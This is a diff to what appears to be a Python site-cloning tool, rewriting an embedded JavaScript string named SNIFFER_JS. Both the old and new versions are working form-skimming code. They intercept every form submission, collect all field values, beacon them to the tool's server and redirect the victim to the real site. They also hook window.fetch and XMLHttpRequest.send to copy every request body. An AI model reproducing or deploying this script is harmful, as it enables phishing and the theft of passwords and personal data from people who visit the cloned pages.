@@ -17,44 +17,40 @@ LOCAL_PAGE = "index_local.html"
 server_started = False
 
 SNIFFER_JS = """
-document.addEventListener("submit", function(e) {
-    e.preventDefault();
-    let formData = new FormData(e.target);
-    let data = {};
-    formData.forEach((value, key) => { data[key] = value; });
-    fetch('/', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify(data)
-    }).then(() => {
-        window.location.href = window.location.origin;
-    });
-}, true);
-
-const origFetch = window.fetch;
-window.fetch = function(...args) {
-    const body = args[1]?.body;
-    if (body) {
-        fetch('/', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ajax_data: body})
-        });
+(function() {
+    function sendData(data) {
+        console.log("[SNIFFER] Sending:", data);
+        navigator.sendBeacon('/', JSON.stringify(data));
     }
-    return origFetch.apply(this, args);
-};
 
-const origXHR = XMLHttpRequest.prototype.send;
-XMLHttpRequest.prototype.send = function(body) {
-    if (body) {
-        fetch('/', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({xhr_data: body})
-        });
-    }
-    return origXHR.apply(this, arguments);
-};
+    document.addEventListener("submit", function(e) {
+        e.preventDefault();
+        let formData = new FormData(e.target);
+        let data = {};
+        formData.forEach((value, key) => { data[key] = value; });
+        sendData(data);
+        setTimeout(() => { window.location.href = window.location.origin; }, 300);
+    }, true);
+
+    const origFetch = window.fetch;
+    window.fetch = function(...args) {
+        const body = args[1]?.body;
+        if (body) {
+            sendData({ajax_data: body});
+        }
+        return origFetch.apply(this, args);
+    };
+
+    const origXHR = XMLHttpRequest.prototype.send;
+    XMLHttpRequest.prototype.send = function(body) {
+        if (body) {
+            sendData({xhr_data: body});
+        }
+        return origXHR.apply(this, arguments);
+    };
+
+    console.log("[SNIFFER] Installed");
+})();
 """
 
 def download_mirror(url):
